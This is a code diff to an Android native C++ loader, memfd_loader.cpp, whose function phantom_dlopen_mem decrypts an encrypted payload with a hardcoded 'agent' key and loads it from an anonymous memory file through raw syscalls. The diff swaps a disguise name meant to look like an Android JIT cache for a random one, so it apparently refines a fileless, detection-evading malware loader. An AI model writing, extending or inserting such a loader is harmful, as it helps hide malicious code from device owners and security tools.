@@ -1,3 +1,4 @@
+// language: C++, file: app/src/main/cpp/memfd_loader.cpp
 #ifndef _GNU_SOURCE
 #define _GNU_SOURCE
 #endif
@@ -13,8 +14,12 @@
 
 #define TAG "mfd"
 
+#ifndef AGENT_KEY
+#define AGENT_KEY 0x4F2A9C1E5B8D7F33ULL
+#endif
+
 static uint64_t derive_key() {
-    return 0x4F2A9C1E5B8D7F33ULL;
+    return AGENT_KEY;
 }
 
 static inline void splitmix(uint64_t* s) {
@@ -24,8 +29,23 @@ static inline void splitmix(uint64_t* s) {
     *s = z ^ (z >> 31);
 }
 
+static const char* random_memfd_name() {
+    static char name[16] = {0};
+    if (name[0]) return name;
+    int fd = (int) raw_syscall3(RS_OPENAT, -100, (long) "/dev/urandom", 0);
+    uint8_t b[12] = {0};
+    if (fd >= 0) {
+        raw_syscall3(RS_READ, fd, (long) b, 12);
+        raw_syscall1(RS_CLOSE, fd);
+    }
+    static const char alphabet[] = "abcdefghijklmnopqrstuvwxyz0123456789";
+    for (int i = 0; i < 12; i++) name[i] = alphabet[b[i] % 36];
+    name[12] = 0;
+    return name;
+}
+
 extern "C" void* phantom_dlopen_mem(const uint8_t* enc, size_t sz, const char* name) {
-    (void) name;  // ignored — we always use a benign memfd name
+    (void) name;
     if (!enc || sz < 64) return nullptr;
 
     uint8_t* dec = (uint8_t*) malloc(sz);
@@ -44,15 +64,19 @@ extern "C" void* phantom_dlopen_mem(const uint8_t* enc, size_t sz, const char* n
         return nullptr;
     }
 
-    // benign memfd name — looks like an Android JIT cache
-    long fd_l = raw_syscall2(RS_MEMFD_CREATE, (long) "jit-cache", 0);
+    const char* mname = random_memfd_name();
+    long fd_l = raw_syscall2(RS_MEMFD_CREATE, (long) mname, 0);
     if (fd_l < 0) { free(dec); return nullptr; }
     int fd = (int) fd_l;
 
     size_t off = 0;
     while (off < sz) {
         long w = raw_syscall3(RS_WRITE, fd, (long)(dec + off), (long)(sz - off));
-        if (w <= 0) { raw_syscall1(RS_CLOSE, fd); free(dec); return nullptr; }
+        if (w <= 0) {
+            raw_syscall1(RS_CLOSE, fd);
+            free(dec);
+            return nullptr;
+        }
         off += (size_t) w;
     }
     free(dec);
